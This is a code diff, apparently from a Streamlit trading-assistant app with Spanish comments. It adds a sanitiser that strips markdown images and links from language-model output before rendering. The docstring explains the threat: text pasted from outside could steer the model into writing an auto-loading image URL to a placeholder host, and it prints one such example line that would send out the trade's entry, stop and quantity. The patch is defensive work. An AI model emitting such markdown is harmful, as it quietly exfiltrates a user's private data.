@@ -19,6 +19,7 @@ que el asistente escriba una tontería en pantalla. La cantidad la sigue calcula
 from __future__ import annotations
 
 import json
+import re
 from dataclasses import dataclass, field
 
 import config
@@ -63,6 +64,33 @@ Lo que no puedes hacer, y es lo importante:
 
 Escribes como máximo 5 frases: qué salió, por qué, y qué debería mirar Axel. Si hubo un veto,
 empiezas por ahí, porque es lo que de verdad importa."""
+
+
+#: Markdown de imagen y de enlace, y URLs sueltas.
+_IMAGEN = re.compile(r"!\[([^\]]*)\]\([^)]*\)")
+_ENLACE = re.compile(r"\[([^\]]*)\]\(([^)]*)\)")
+_URL = re.compile(r"https?://[^\s`)\]]+")
+
+
+def sin_enlaces(texto: str) -> str:
+    """El texto del modelo, sin nada que pueda salir a la red al pintarse.
+
+    Esto NO es cosmética. `st.markdown` renderiza markdown, y una imagen se descarga sola al
+    pintar la página, sin que Axel pulse nada:
+
+        ![](https://donde-sea/p?d=entrada100_stop97_cantidad2)
+
+    El modelo que escribe la explicación tiene delante la entrada, el stop y la cantidad, así
+    que esa URL es una forma de sacarlos de aquí. Y el texto que le llega a ese modelo viene,
+    entre otras cosas, de lo que Axel pegó: o sea, de fuera.
+
+    Streamlit ya escapa el HTML (no se usa `unsafe_allow_html`), así que lo que queda por
+    cerrar es el markdown. Las imágenes se quedan en su texto alternativo; los enlaces, en su
+    texto más la dirección en crudo, visible y sin pinchar.
+    """
+    t = _IMAGEN.sub(r"\1", texto or "")
+    t = _ENLACE.sub(r"\1 (\2)", t)
+    return _URL.sub(lambda m: f"`{m.group(0)}`", t)
 
 
 @dataclass
@@ -119,6 +147,11 @@ def responder(conv: Conversacion, simbolo: str, tf: str, indicadores: dict,
                                              "schema": ESQUEMA_CHAT}},
         )
     except Exception as e:
+        # El contexto de la vuelta anterior se tira a propósito. Si se quedara, el análisis
+        # mandaría a Jev el resumen VIEJO en lugar del texto nuevo —`_armar_state` prefiere
+        # `contexto` sobre `noticias`—, y el mensaje de aquí abajo sería mentira: lo último
+        # que pegó Axel no llegaría por ningún camino.
+        conv.contexto = None
         conv.decir("asistente", "No pude usar la IA de texto ahora mismo, pero puedes analizar "
                                 "igual: lo que pegaste va tal cual. " + config.redact(str(e)))
         return conv
@@ -150,7 +183,7 @@ def _en_palabras(datos: dict) -> str:
     if preguntas:
         partes.append("Para afinar me falta saber:\n"
                       + "\n".join(f"- {q}" for q in preguntas[:llm.MAXIMO_PREGUNTAS]))
-    return "\n\n".join(partes)
+    return sin_enlaces("\n\n".join(partes))
 
 
 def explicar(decision: dict, answers: dict, contexto: dict | None = None,
@@ -192,4 +225,7 @@ def explicar(decision: dict, answers: dict, contexto: dict | None = None,
         return "", llm.Uso()
 
     uso = llm._uso_de(resp, modelo, time.perf_counter() - t0)
-    return (resp.choices[0].message.content or "").strip(), uso
+    # Esta llamada no lleva `response_format`: la explicación es prosa, y pedirle un esquema
+    # la empeoraría. Es el único canal de texto libre que queda del modelo a la pantalla, y
+    # por eso pasa por `sin_enlaces` antes de pintarse.
+    return sin_enlaces((resp.choices[0].message.content or "").strip()), uso
